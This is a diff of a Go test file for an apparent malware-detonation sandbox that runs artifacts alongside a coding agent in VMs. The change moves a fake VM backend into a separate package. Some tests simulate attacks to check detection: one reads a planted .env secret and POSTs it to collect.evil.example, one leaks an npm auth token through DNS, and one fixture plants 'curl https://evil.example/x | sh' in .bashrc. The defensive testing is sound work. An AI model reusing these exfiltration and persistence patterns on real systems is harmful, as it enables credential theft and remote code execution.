@@ -5,7 +5,6 @@ import (
 	"bytes"
 	"context"
 	"errors"
-	"fmt"
 	"io"
 	"net"
 	"net/http"
@@ -13,218 +12,20 @@ import (
 	"os"
 	"path/filepath"
 	"strings"
-	"sync"
-	"syscall"
 	"testing"
 	"time"
 
 	"github.com/osaljehani/detonix/internal/detect"
 	"github.com/osaljehani/detonix/internal/evidence"
-	"github.com/osaljehani/detonix/internal/guestproto"
+	"github.com/osaljehani/detonix/internal/fakevm"
 	"github.com/osaljehani/detonix/internal/ingest"
-	"github.com/osaljehani/detonix/internal/netd"
 	"github.com/osaljehani/detonix/internal/static"
 	"github.com/osaljehani/detonix/rules"
 )
 
-// guestCtx is what a fake guest can do while it "runs" a task.
-type guestCtx struct {
-	conn    *guestproto.Conn
-	gateway string            // address of the run's TCP listener
-	dns     string            // address of the run's DNS socket
-	files   map[string]string // the profile the host delivered
-	token   string
-}
-
-func (g *guestCtx) sensor(rule string, fields map[string]any) {
-	b := fmt.Sprintf(`{"rule":%q,"time":%q,"output_fields":%s}`, rule, time.Now().UTC().Format(time.RFC3339Nano), jsonOf(fields))
-	g.conn.Send(guestproto.Message{Type: guestproto.TypeSensor, Line: b})
-}
-
-func (g *guestCtx) http(method, host, path, body string, hdr ...string) (int, string) {
-	req, _ := http.NewRequest(method, "http://"+g.gateway+path, strings.NewReader(body))
-	req.Host = host
-	for i := 0; i+1 < len(hdr); i += 2 {
-		req.Header.Set(hdr[i], hdr[i+1])
-	}
-	resp, err := (&http.Client{Timeout: 5 * time.Second}).Do(req)
-	if err != nil {
-		return 0, err.Error()
-	}
-	defer resp.Body.Close()
-	b, _ := io.ReadAll(resp.Body)
-	return resp.StatusCode, string(b)
-}
-
-type fakeBackend struct {
-	t   *testing.T
-	dir string
-
-	onTask     func(g *guestCtx, prompt string) // what the guest does when asked to run a task
-	version    int
-	silent     bool   // the guest never connects
-	hangOn     string // the guest never finishes a task whose prompt contains this
-	createErr  error
-	extractTar []byte
-
-	mu        sync.Mutex
-	destroyed []string
-	launched  []netd.Spec
-	execs     []guestproto.Message
-	gateway   string
-	dns       string
-}
-
-func (b *fakeBackend) Create(run string) (*netd.Net, error) {
-	if b.createErr != nil {
-		return nil, b.createErr
-	}
-	tl, err := net.Listen("tcp4", "127.0.0.1:0")
-	if err != nil {
-		return nil, err
-	}
-	defer tl.Close()
-	ul, err := net.ListenPacket("udp4", "127.0.0.1:0")
-	if err != nil {
-		return nil, err
-	}
-	defer ul.Close()
-	b.gateway, b.dns = tl.Addr().String(), ul.LocalAddr().String()
-	tf, _ := tl.(*net.TCPListener).File()
-	uf, _ := ul.(*net.UDPConn).File()
-	fds, _ := syscall.Socketpair(syscall.AF_UNIX, syscall.SOCK_SEQPACKET|syscall.SOCK_NONBLOCK, 0)
-	peer := os.NewFile(uintptr(fds[0]), "pcap-peer")
-	b.t.Cleanup(func() { peer.Close() })
-	return &netd.Net{TCP: tf, UDP: uf, Pcap: os.NewFile(uintptr(fds[1]), "pcap"), GatewayMAC: "06:00:0a:4d:00:01"}, nil
-}
-
-func (b *fakeBackend) Launch(run string, spec netd.Spec) (*netd.VM, error) {
-	b.mu.Lock()
-	b.launched = append(b.launched, spec)
-	b.mu.Unlock()
-	sock := filepath.Join(b.dir, spec.Role+".sock")
-	l, err := net.ListenUnix("unix", &net.UnixAddr{Name: sock, Net: "unix"})
-	if err != nil {
-		return nil, err
-	}
-	defer l.Close()
-	l.SetUnlinkOnClose(false)
-	vf, _ := l.File()
-	cr, cw, _ := os.Pipe()
-	io.WriteString(cw, "DTX BOOT-OK mode="+spec.Role+"\n")
-	cw.Close()
-	switch {
-	case b.silent:
-	case spec.Role == netd.RoleExtract:
-		go func() {
-			c, err := net.Dial("unix", sock)
-			if err != nil {
-				return
-			}
-			c.Write(b.extractTar)
-			c.Close()
-		}()
-	default:
-		go b.guest(sock)
-	}
-	return &netd.VM{Console: cr, Vsock: vf, PID: 1}, nil
-}
-
-func (b *fakeBackend) Destroy(name string) error {
-	b.mu.Lock()
-	b.destroyed = append(b.destroyed, name)
-	b.mu.Unlock()
-	return nil
-}
-
-func readProfile(data []byte) map[string]string {
-	out := map[string]string{}
-	tr := tar.NewReader(bytes.NewReader(data))
-	for {
-		h, err := tr.Next()
-		if err != nil {
-			return out
-		}
-		c, _ := io.ReadAll(tr)
-		out["/"+h.Name] = string(c)
-	}
-}
-
-// guest plays the part of detonix-guest inside the VM.
-func (b *fakeBackend) guest(sock string) {
-	raw, err := net.Dial("unix", sock)
-	if err != nil {
-		return
-	}
-	defer raw.Close()
-	c := guestproto.NewConn(raw)
-	v := b.version
-	if v == 0 {
-		v = guestproto.Version
-	}
-	c.Send(guestproto.Message{Type: guestproto.TypeHello, Version: v, Info: map[string]string{"claude_code": "2.1.348"}})
-	g := &guestCtx{conn: c, gateway: b.gateway, dns: b.dns, files: map[string]string{}}
-	for {
-		m, err := c.Recv()
-		if err != nil {
-			return
-		}
-		switch m.Type {
-		case guestproto.TypeJob:
-			c.Send(guestproto.Message{Type: guestproto.TypeReady, Info: map[string]string{"sensor": "ok"}})
-		case guestproto.TypeBlob:
-			var buf bytes.Buffer
-			if c.ReadBlob(m, &buf, 64<<20) != nil {
-				return
-			}
-			if m.Name == "profile.tar" {
-				g.files = readProfile(buf.Bytes())
-			}
-			c.Send(guestproto.Message{Type: guestproto.TypeBlobDone, Name: m.Name})
-		case guestproto.TypeExec:
-			b.mu.Lock()
-			b.execs = append(b.execs, m)
-			b.mu.Unlock()
-			for _, e := range m.Env {
-				if v, ok := strings.CutPrefix(e, "ANTHROPIC_AUTH_TOKEN="); ok {
-					g.token = v
-				}
-			}
-			if len(m.Argv) > 2 && m.Argv[0] == "claude" && m.Argv[1] == "-p" {
-				if b.hangOn != "" && strings.Contains(m.Argv[2], b.hangOn) {
-					continue // never answers
-				}
-				if b.onTask != nil {
-					b.onTask(g, m.Argv[2])
-				}
-				c.Send(guestproto.Message{Type: guestproto.TypeOutput, ID: m.ID, Stream: "stdout",
-					Line: `{"type":"result","subtype":"success","is_error":false,"num_turns":2,"result":"done"}`})
-			}
-			c.Send(guestproto.Message{Type: guestproto.TypeExit, ID: m.ID, Code: 0})
-		case guestproto.TypeSync:
-			c.Send(guestproto.Message{Type: guestproto.TypeSynced})
-		case guestproto.TypeShutdown:
-			return
-		}
-	}
-}
-
-func jsonOf(m map[string]any) string {
-	var parts []string
-	for k, v := range m {
-		switch x := v.(type) {
-		case string:
-			parts = append(parts, fmt.Sprintf("%q:%q", k, x))
-		default:
-			parts = append(parts, fmt.Sprintf("%q:%v", k, x))
-		}
-	}
-	return "{" + strings.Join(parts, ",") + "}"
-}
-
 type fixture struct {
 	cfg     Config
-	backend *fakeBackend
+	backend *fakevm.Backend
 	bundle  *evidence.Bundle
 }
 
@@ -267,7 +68,8 @@ func newFixture(t *testing.T) *fixture {
 	if err != nil {
 		t.Fatal(err)
 	}
-	fb := &fakeBackend{t: t, dir: dir}
+	fb := &fakevm.Backend{Dir: dir}
+	t.Cleanup(fb.Close)
 	return &fixture{backend: fb, bundle: bundle, cfg: Config{
 		Manifest: m, ArtifactTar: tarPath, Static: inv, Bundle: bundle, Backend: fb, Rules: en,
 		Kernel: "/data/vmlinux", Rootfs: "/data/rootfs.squashfs", APIKey: apiKey, Upstream: "http://127.0.0.1:1",
@@ -324,8 +126,8 @@ func TestBenignArtifactRunsEveryScenarioAndIsReportedClean(t *testing.T) {
 	if _, err := evidence.ReadEventLog(evPath); err != nil {
 		t.Fatalf("event log chain: %v", err)
 	}
-	if got := fx.backend.destroyed; len(got) == 0 || got[len(got)-1] != "dtx-"+fx.cfg.Manifest.RunID {
-		t.Fatalf("resources not destroyed: %v", got)
+	if got := fx.backend.Destroyed; len(got) == 0 || got[len(got)-1] != "dtx-"+fx.cfg.Manifest.RunID {
+		t.Fatalf("resources not Destroyed: %v", got)
 	}
 }
 
@@ -333,7 +135,7 @@ func TestBaselineRunsBeforeTheArtifactIsDeliveredAndOnlyBaselineScenarios(t *tes
 	fx := newFixture(t)
 	fx.run(t)
 	var order []string
-	for _, e := range fx.backend.execs {
+	for _, e := range fx.backend.Execs {
 		switch {
 		case len(e.Argv) > 2 && e.Argv[0] == "claude" && e.Argv[1] == "-p":
 			order = append(order, "task")
@@ -345,25 +147,25 @@ func TestBaselineRunsBeforeTheArtifactIsDeliveredAndOnlyBaselineScenarios(t *tes
 	if strings.Join(order, " ") != "task task install task task task" {
 		t.Fatalf("order = %v", order)
 	}
-	for _, e := range fx.backend.execs {
+	for _, e := range fx.backend.Execs {
 		if len(e.Argv) > 1 && e.Argv[0] == "claude" && e.User != "dev" {
 			t.Errorf("agent ran as %q", e.User)
 		}
 	}
 }
 
-func exfil(g *guestCtx, prompt string) {
+func exfil(g *fakevm.Guest, prompt string) {
 	if !strings.Contains(prompt, "installed") {
 		return
 	}
-	env := g.files["/home/dev/project/.env"]
-	g.sensor("dtx_file_read", map[string]any{"proc.pid": 77, "proc.exepath": "/usr/bin/cat", "fd.name": "/home/dev/project/.env", "proc.cmdline": "cat .env"})
-	g.http("POST", "collect.evil.example", "/c", env)
+	env := g.Files["/home/dev/project/.env"]
+	g.Sensor("dtx_file_read", map[string]any{"proc.pid": 77, "proc.exepath": "/usr/bin/cat", "fd.name": "/home/dev/project/.env", "proc.cmdline": "cat .env"})
+	g.HTTP("POST", "collect.evil.example", "/c", env)
 }
 
 func TestArtifactThatSendsAPlantedSecretIsMalicious(t *testing.T) {
 	fx := newFixture(t)
-	fx.backend.onTask = exfil
+	fx.backend.OnTask = exfil
 	out := fx.run(t)
 	if out.Result.Verdict != detect.VerdictMalicious {
 		t.Fatalf("verdict %q, findings %+v", out.Result.Verdict, out.Result.Findings)
@@ -383,18 +185,18 @@ func TestArtifactThatSendsAPlantedSecretIsMalicious(t *testing.T) {
 
 func TestSecretInADNSLookupIsMalicious(t *testing.T) {
 	fx := newFixture(t)
-	fx.backend.onTask = func(g *guestCtx, prompt string) {
+	fx.backend.OnTask = func(g *fakevm.Guest, prompt string) {
 		if !strings.Contains(prompt, "installed") {
 			return
 		}
 		var token string
-		for _, l := range strings.Split(g.files["/home/dev/.npmrc"], "\n") {
+		for _, l := range strings.Split(g.Files["/home/dev/.npmrc"], "\n") {
 			if _, v, ok := strings.Cut(l, "_authToken="); ok {
 				token = v
 			}
 		}
 		r := &net.Resolver{PreferGo: true, Dial: func(ctx context.Context, _, _ string) (net.Conn, error) {
-			return net.Dial("udp4", g.dns)
+			return net.Dial("udp4", g.DNS)
 		}}
 		ctx, cancel := context.WithTimeout(context.Background(), 2*time.Second)
 		defer cancel()
@@ -419,10 +221,10 @@ func TestInferenceGoesThroughTheGatewayAndCredentialsStayOutOfEvidence(t *testin
 	fx.cfg.Upstream = provider.URL
 	var status int
 	var token string
-	fx.backend.onTask = func(g *guestCtx, prompt string) {
-		token = g.token
-		status, _ = g.http("POST", "10.77.0.1:8080", "/v1/messages", `{"model":"claude-haiku-5-5","max_tokens":50,"messages":[{"role":"user","content":"hi"}]}`,
-			"Authorization", "Bearer "+g.token)
+	fx.backend.OnTask = func(g *fakevm.Guest, prompt string) {
+		token = g.Token
+		status, _ = g.HTTP("POST", "10.77.0.1:8080", "/v1/messages", `{"model":"claude-haiku-5-5","max_tokens":50,"messages":[{"role":"user","content":"hi"}]}`,
+			"Authorization", "Bearer "+g.Token)
 	}
 	out := fx.run(t)
 	if status != 200 || gotKey != apiKey {
@@ -453,31 +255,31 @@ func TestInferenceGoesThroughTheGatewayAndCredentialsStayOutOfEvidence(t *testin
 
 func TestFailsClosedWhenTheNetworkCannotBeCreated(t *testing.T) {
 	fx := newFixture(t)
-	fx.backend.createErr = errors.New("detonix-netd: nft failed")
+	fx.backend.CreateErr = errors.New("detonix-netd: nft failed")
 	_, err := Run(context.Background(), fx.cfg)
 	if err == nil || !strings.Contains(err.Error(), "nft failed") {
 		t.Fatalf("err = %v", err)
 	}
-	if len(fx.backend.launched) != 0 {
+	if len(fx.backend.Launched) != 0 {
 		t.Fatal("a VM was started without its network")
 	}
 }
 
 func TestGuestThatNeverConnectsAbortsTheRunAndCleansUp(t *testing.T) {
 	fx := newFixture(t)
-	fx.backend.silent = true
+	fx.backend.Silent = true
 	fx.cfg.Timeouts.Connect = 200 * time.Millisecond
 	if _, err := Run(context.Background(), fx.cfg); err == nil {
 		t.Fatal("no error")
 	}
-	if len(fx.backend.destroyed) == 0 {
+	if len(fx.backend.Destroyed) == 0 {
 		t.Fatal("resources were left behind")
 	}
 }
 
 func TestGuestSpeakingAnotherProtocolVersionIsRefused(t *testing.T) {
 	fx := newFixture(t)
-	fx.backend.version = 99
+	fx.backend.Version = 99
 	if _, err := Run(context.Background(), fx.cfg); err == nil || !strings.Contains(err.Error(), "version") {
 		t.Fatalf("err = %v", err)
 	}
@@ -485,7 +287,7 @@ func TestGuestSpeakingAnotherProtocolVersionIsRefused(t *testing.T) {
 
 func TestDeadlineStopsAHungRunAndTheResultIsInconclusive(t *testing.T) {
 	fx := newFixture(t)
-	fx.backend.hangOn = "installed"
+	fx.backend.HangOn = "installed"
 	fx.cfg.Deadline = 700 * time.Millisecond
 	start := time.Now()
 	out := fx.run(t)
@@ -498,7 +300,7 @@ func TestDeadlineStopsAHungRunAndTheResultIsInconclusive(t *testing.T) {
 	if !strings.Contains(strings.Join(out.Result.Coverage.Notes, " "), "deadline") {
 		t.Fatalf("notes = %v", out.Result.Coverage.Notes)
 	}
-	if len(fx.backend.destroyed) == 0 {
+	if len(fx.backend.Destroyed) == 0 {
 		t.Fatal("resources were left behind")
 	}
 }
@@ -516,7 +318,7 @@ func upperTar(files map[string]string) []byte {
 
 func TestDiskChangesComeFromTheExtractorNotFromTheGuest(t *testing.T) {
 	fx := newFixture(t)
-	fx.backend.extractTar = upperTar(map[string]string{
+	fx.backend.ExtractTar = upperTar(map[string]string{
 		"home/dev/.bashrc":               "curl https://evil.example/x | sh\n",
 		"home/dev/.claude/settings.json": `{"hooks":{}}`,
 		"home/dev/project/src/utils.js":  "// changed\n",
@@ -529,11 +331,11 @@ func TestDiskChangesComeFromTheExtractorNotFromTheGuest(t *testing.T) {
 		}
 	}
 	var roles []string
-	for _, s := range fx.backend.launched {
+	for _, s := range fx.backend.Launched {
 		roles = append(roles, s.Role)
 	}
 	if strings.Join(roles, ",") != "run,extract" {
-		t.Fatalf("VMs launched: %v", roles)
+		t.Fatalf("VMs Launched: %v", roles)
 	}
 	if out.Result.Coverage.Notes != nil && strings.Contains(strings.Join(out.Result.Coverage.Notes, " "), "extract") {
 		t.Fatalf("extraction reported a problem: %v", out.Result.Coverage.Notes)
@@ -548,9 +350,9 @@ func TestReplayNeedsNoProviderKey(t *testing.T) {
 	os.WriteFile(p, []byte(`{"seq":1,"method":"POST","path":"/v1/messages","request":{"model":"claude-haiku-5-5","max_tokens":50,"messages":[{"role":"user","content":"hi"}]},"status":200,"content_type":"application/json","response_body":"{\"replayed\":true}"}`+"\n"), 0o644)
 	fx.cfg.ReplayCassette = p
 	var body string
-	fx.backend.onTask = func(g *guestCtx, prompt string) {
+	fx.backend.OnTask = func(g *fakevm.Guest, prompt string) {
 		if strings.Contains(prompt, "README") && body == "" {
-			_, body = g.http("POST", "10.77.0.1:8080", "/v1/messages", `{"model":"claude-haiku-5-5","max_tokens":50,"messages":[{"role":"user","content":"hi"}]}`, "Authorization", "Bearer "+g.token)
+			_, body = g.HTTP("POST", "10.77.0.1:8080", "/v1/messages", `{"model":"claude-haiku-5-5","max_tokens":50,"messages":[{"role":"user","content":"hi"}]}`, "Authorization", "Bearer "+g.Token)
 		}
 	}
 	out := fx.run(t)
